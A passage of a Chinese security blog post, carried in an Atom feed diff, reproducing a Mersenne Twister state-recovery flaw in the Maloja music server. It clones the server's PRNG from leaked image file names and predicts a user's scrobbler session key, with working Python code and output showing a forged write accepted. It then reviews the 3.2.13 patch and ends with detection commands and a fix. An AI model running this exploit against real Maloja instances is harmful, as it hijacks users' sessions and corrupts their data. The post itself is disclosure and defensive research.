class=&#34;number&#34;&gt;32&lt;/span&gt;)                     &lt;span class=&#34;comment&#34;&gt;# 先让它 twist 一次&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;st = list(r.getstate()[&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;][:&lt;span class=&#34;number&#34;&gt;624&lt;/span&gt;]); idx = r.getstate()[&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;][&lt;span class=&#34;number&#34;&gt;-1&lt;/span&gt;]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;n = r.getrandbits(&lt;span class=&#34;number&#34;&gt;128&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;print([hex(temper(s)) &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; s &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; st[idx:idx+&lt;span class=&#34;number&#34;&gt;4&lt;/span&gt;]])&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;print([hex((n &amp;gt;&amp;gt; (&lt;span class=&#34;number&#34;&gt;32&lt;/span&gt;*i)) &amp;amp; &lt;span class=&#34;number&#34;&gt;0xffffffff&lt;/span&gt;) &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; i &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; range(&lt;span class=&#34;number&#34;&gt;4&lt;/span&gt;)])&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# [&amp;#x27;0xbb91433a&amp;#x27;, &amp;#x27;0x29a7245&amp;#x27;, &amp;#x27;0xd1f6f86c&amp;#x27;, &amp;#x27;0xd340bbcd&amp;#x27;]&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# [&amp;#x27;0xbb91433a&amp;#x27;, &amp;#x27;0x29a7245&amp;#x27;, &amp;#x27;0xd1f6f86c&amp;#x27;, &amp;#x27;0xd340bbcd&amp;#x27;]&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;所以把名字  &lt;code&gt;int(hex, 16)&lt;/code&gt;  之后按  &lt;code&gt;(n &amp;gt;&amp;gt; 0) &amp;amp; 0xffffffff&lt;/code&gt; 、 &lt;code&gt;&amp;gt;&amp;gt; 32&lt;/code&gt; 、 &lt;code&gt;&amp;gt;&amp;gt; 64&lt;/code&gt; 、 &lt;code&gt;&amp;gt;&amp;gt; 96&lt;/code&gt;  拆开，就是生成器依次吐出的 4 个 word。MT19937 的状态是 624 个 word（19937 位），156 个名字乘 4 正好是 624。对每个 word 做 untemper（逆掉 temper 的那串移位异或），再  &lt;code&gt;random.Random().setstate((3, state + [624], None))&lt;/code&gt; ，就得到服务器里那台生成器的状态：&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;def&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;untemper&lt;/span&gt;(&lt;span class=&#34;params&#34;&gt;y&lt;/span&gt;):&lt;/span&gt;                      &lt;span class=&#34;comment&#34;&gt;# 逐位逆 tempering&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; unR(unL(unL(unR(y, &lt;span class=&#34;number&#34;&gt;18&lt;/span&gt;), &lt;span class=&#34;number&#34;&gt;15&lt;/span&gt;, &lt;span class=&#34;number&#34;&gt;0xefc60000&lt;/span&gt;), &lt;span class=&#34;number&#34;&gt;7&lt;/span&gt;, &lt;span class=&#34;number&#34;&gt;0x9d2c5680&lt;/span&gt;), &lt;span class=&#34;number&#34;&gt;11&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;w = []&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; nm &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; names[:&lt;span class=&#34;number&#34;&gt;156&lt;/span&gt;]:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    n = int(nm, &lt;span class=&#34;number&#34;&gt;16&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    w += [(n &amp;gt;&amp;gt; (&lt;span class=&#34;number&#34;&gt;32&lt;/span&gt;*i)) &amp;amp; &lt;span class=&#34;number&#34;&gt;0xffffffff&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; i &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; range(&lt;span class=&#34;number&#34;&gt;4&lt;/span&gt;)]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;r = random.Random(); r.setstate((&lt;span class=&#34;number&#34;&gt;3&lt;/span&gt;, tuple([untemper(x) &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; x &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; w[:&lt;span class=&#34;number&#34;&gt;624&lt;/span&gt;]] + [&lt;span class=&#34;number&#34;&gt;624&lt;/span&gt;]), &lt;span class=&#34;literal&#34;&gt;None&lt;/span&gt;))&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;print([&lt;span class=&#34;string&#34;&gt;&amp;quot;%030x&amp;quot;&lt;/span&gt; % r.getrandbits(&lt;span class=&#34;number&#34;&gt;128&lt;/span&gt;) &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; _ &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; range(&lt;span class=&#34;number&#34;&gt;4&lt;/span&gt;)] == names[&lt;span class=&#34;number&#34;&gt;156&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;160&lt;/span&gt;])&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;state cloned from first 156 names; predicts names 157-160: True&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;有一个细节公告里没提：服务器在出第一个图片名之前已经抽过不少数（setup 阶段的 API key 64 次抽选、后台密码 32 次，还有启动时别的调用），所以这 624 个 word 多半横跨了一次 twist 的边界，并不是从状态数组下标 0 开始的。克隆照样成立，因为 twist 是逐 word 的递推  &lt;code&gt;s&#39;[i] = s[i+397] ^ f(s[i], s[i+1])&lt;/code&gt; ，整个窗口平移 k 位递推形式不变，twist 和移位可交换。624 个连续输出就是一个滑动窗口，落在周期哪里都等价于那个时刻的状态数组。拿  &lt;code&gt;random.Random&lt;/code&gt;  预消费 k 个 word 再取 160 个 128 位数来测，k 取 0、1、5、33、100、311、622、623 八组，预测第 157 到 160 个名字全部命中（8/8）。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798759540424-x0u0c-fig2_window.png?v=4&#34; alt=&#34;CPython getrandbits 的四个 word 从低位排起，624 个 word 的滑动窗口在任意 k 位置都能克隆状态，实测 8 组全中&#34; /&gt;&lt;/p&gt;
+&lt;div class=&#34;note info&#34;&gt;
+&lt;p&gt;顺带测了一下 155 个名字（620 个 word）：补 4 个零 word 后照样  &lt;code&gt;setstate&lt;/code&gt; ，预测第 157 到 160 个名字还是对得上。窗口正好落在周期起点时，前 55 个名字一直对，第 56 个开始出现错位，因为下一次 twist 的头几个输出只用到窗口前段的 word，缺的 4 个到输出序号 224 之后才参与运算。156 个名字是把整份状态完全固定下来的下限，预测一步的下限可以更低，低多少取决于窗口落在周期的哪个位置。&lt;/p&gt;
+&lt;/div&gt;
+&lt;h2 id=&#34;预测出来的会话密钥&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#预测出来的会话密钥&#34;&gt;#&lt;/a&gt; 预测出来的会话密钥&lt;/h2&gt;
+&lt;p&gt;克隆出来的状态先连抽 4 个  &lt;code&gt;getrandbits(128)&lt;/code&gt;  对上第 157 到 160 个名字，此时位置和服务器的生成器对齐。等 owner 的 scrobbler 调一次  &lt;code&gt;auth.getMobileSession&lt;/code&gt; ，服务器用  &lt;code&gt;random.choice&lt;/code&gt;  出了 64 个字符。攻击者这边拿克隆的生成器模拟同样的 64 次抽选（每次  &lt;code&gt;getrandbits(6)&lt;/code&gt; ，值 ≥62 就重抽），结果逐字相同（下面只留头尾）：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;predicted  KbWKYYsS…xOcw3USu6Kw1zGm     64 chars&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;owner      KbWKYYsS…xOcw3USu6Kw1zGm     64 chars&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;拿它去调  &lt;code&gt;track.scrobble&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;sk=&amp;lt;predicted&amp;gt;  → 200 &amp;#123;&amp;quot;scrobbles&amp;quot;: &amp;#123;&amp;quot;@attr&amp;quot;: &amp;#123;&amp;quot;ignored&amp;quot;: 0&amp;#125;&amp;#125;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;sk=&amp;lt;random 64 个 Z&amp;gt; → 403 &amp;#123;&amp;quot;error&amp;quot;: 9, &amp;quot;message&amp;quot;: &amp;quot;Invalid session key&amp;quot;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;公开接口  &lt;code&gt;/apis/mlj_1/scrobbles&lt;/code&gt;  里紧跟着出现了一条  &lt;code&gt;(&#39;lab-marker&#39;, [&#39;INJECTED-attack&#39;])&lt;/code&gt; ，是这一次写入的。&lt;/p&gt;
+&lt;h2 id=&#34;3213-只改了-generate_key&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#3213-只改了-generate_key&#34;&gt;#&lt;/a&gt; 3.2.13 只改了 generate_key&lt;/h2&gt;
+&lt;p&gt;3.2.13 的提交  &lt;code&gt;2d599601&lt;/code&gt; （12 月 23 日）标题是 Replace pseudo-random session key generation，改的就是两个  &lt;code&gt;generate_key&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;--- a/maloja/apis/audioscrobbler.py&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;+++ b/maloja/apis/audioscrobbler.py&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;@@ -41,12 +43,8 @@ def get_method(self,pathnodes,keys):&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; 	def generate_key(self,client):&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		key = &amp;quot;&amp;quot;.join(&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		    str(&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		        random.choice(&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		            list(range(10)) + list(&amp;quot;abcdefghijklmnopqrstuvwxyz&amp;quot;) +&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		            list(&amp;quot;ABCDEFGHIJKLMNOPQRSTUVWXYZ&amp;quot;))) for _ in range(64))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+		alphabet = string.ascii_letters + string.digits&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+		key = &amp;quot;&amp;quot;.join(secrets.choice(alphabet) for _ in range(64))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; 		self.mobile_sessions[key] = client&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; 		return key&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;audioscrobbler_legacy.py:127&lt;/code&gt;  的同名函数一起换了。把两个 tag 的  &lt;code&gt;maloja/&lt;/code&gt;  目录逐文件比对，除了  &lt;code&gt;__pkginfo__.py&lt;/code&gt;  的版本号，只有这两个文件不同， &lt;code&gt;images.py:169&lt;/code&gt;  的那行  &lt;code&gt;&#39;%030x&#39; % random.getrandbits(128)&lt;/code&gt;  原封不动。&lt;/p&gt;
+&lt;p&gt;3.2.13 上拿同一套脚本重跑：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;collected 160 names in 320.9s, 320 requests&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;state cloned from first 156 names; predicts names 157-160: True&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;VICTIM auth.getMobileSession -&amp;gt; 200 &amp;#123;&amp;quot;session&amp;quot;: &amp;#123;&amp;quot;key&amp;quot;: &amp;quot;BJxLWn7I…&amp;quot;&amp;#125;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;predicted: oacB51BMWxmkIgfXywLJ5wISvPqdyyzpbjuwR2sUUvwNpoe8ZskvXJTaDdJqS5iD&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;MATCH: False&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;密钥这一步确实断了：算出来的 key 提交  &lt;code&gt;track.scrobble&lt;/code&gt;  是 403，owner 自己的真 key 是 200。但状态克隆还活着，接着访问第 161 到 165 个 artist，用克隆状态预测出来的五个名字和服务器给的一字不差：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;predicted  [&amp;#x27;96ac858532ef465028d47d4e6259d8e2&amp;#x27;, &amp;#x27;c385b985959e4f6905d95c081798fc5b&amp;#x27;, ...]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;actual     [&amp;#x27;96ac858532ef465028d47d4e6259d8e2&amp;#x27;, &amp;#x27;c385b985959e4f6905d95c081798fc5b&amp;#x27;, ...]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;match: True&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;也就是说 3.2.13 升级后  &lt;code&gt;/cacheimages&lt;/code&gt;  这条 MT 输出口还开着，只是当下同进程里没有用  &lt;code&gt;random&lt;/code&gt;  生成凭据的代码了。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798759545152-63r29-fig3_result.png?v=4&#34; alt=&#34;3.2.12 与 3.2.13 的对照：3.2.13 仍能克隆状态并预测第 157 到 160 个名字，只是会话密钥换成 secrets 后算不出来&#34; /&gt;翻一遍 3.2.13 的源码，还在碰  &lt;code&gt;random&lt;/code&gt;  的只剩这些：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;maloja/images.py:169   targetname = &amp;#x27;%030x&amp;#x27; % random.getrandbits(128)   # 就是本条泄露&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;maloja/images.py:279   result = random.choice(images)                   # 本地图片轮换&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;maloja/setup.py:49     randomstring()                                   # 首次启动生成后台密码&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;doreah/keystore.py:15  randomstring()                                   # 首次启动生成 API key&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;后两处发生在观察窗口之前。MT 的 twist 不可逆，逆一次有 31 维的核（ &lt;code&gt;s[0]&lt;/code&gt;  的低 31 位被丢掉），往回倒推两步就是 62 位不确定，启动时生成的那两个值算不回来。所以 3.2.13 现在的利用链是断的，可泄露口本身并没有修，报告里提议的  &lt;code&gt;secrets.token_hex&lt;/code&gt;  改图片名没有被采纳。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798761782288-t0gry-fig4_patch.png?v=4&#34; alt=&#34;3.2.13 的补丁只改了 audioscrobbler.py 与 audioscrobbler_legacy.py 的 generate_key，images.py 第 169 行的 random.getrandbits(128) 原样保留&#34; /&gt;&lt;/p&gt;
+&lt;div class=&#34;note warning&#34;&gt;
+&lt;p&gt;3.2.13 的  &lt;code&gt;mobile_sessions&lt;/code&gt;  是内存里的 dict，升级后重启一次进程，补丁前签发的会话密钥就全部失效；只升级不重启，旧 key 还留在里面。另外  &lt;code&gt;import random&lt;/code&gt;  在  &lt;code&gt;audioscrobbler.py&lt;/code&gt;  里还在，只是没人用了，不要被它误导。&lt;/p&gt;
+&lt;/div&gt;
+&lt;h2 id=&#34;自己查一下实例&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#自己查一下实例&#34;&gt;#&lt;/a&gt; 自己查一下实例&lt;/h2&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# 看 /image 的跳转是不是 32 位 hex 的 /cacheimages/&amp;lt;name&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;curl -sI &lt;span class=&#34;string&#34;&gt;&amp;#x27;https://&amp;lt;your-maloja&amp;gt;/image?artist_id=1&amp;#x27;&lt;/span&gt; | grep -i location&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# 看还有哪些代码在用 random&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;grep -rn &lt;span class=&#34;string&#34;&gt;&amp;quot;random\.&amp;quot;&lt;/span&gt; maloja/ | grep -v &lt;span class=&#34;string&#34;&gt;&amp;quot;dev/&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# 看版本（3.2.13 已把 generate_key 换成 secrets.choice）&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;python -m maloja version&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;如果  &lt;code&gt;/image&lt;/code&gt;  的 Location 还是  &lt;code&gt;/cacheimages/&lt;/code&gt;  加 32 个 hex，说明这条泄露还开着。把  &lt;code&gt;images.py:169&lt;/code&gt;  换成  &lt;code&gt;secrets.token_hex(16)&lt;/code&gt;  就能把口子堵上，长度一样是 32 个 hex，旧文件名继续读，新下载的图用新名字，不影响缓存表的现有行。&lt;/p&gt;
+</content>
+        <category term="漏洞复现" />
+        <category term="CVE-2026-160823" />
+        <category term="Maloja" />
+        <category term="Mersenne Twister" />
+        <category term="随机数预测" />
+        <category term="Python" />
+        <category term="GHSA-pq3h-rv34-34rm" />
+        <category term="PRNG" />
+        <updated>2026-12-31T23:46:36.000Z</updated>
+    </entry>
+</feed>
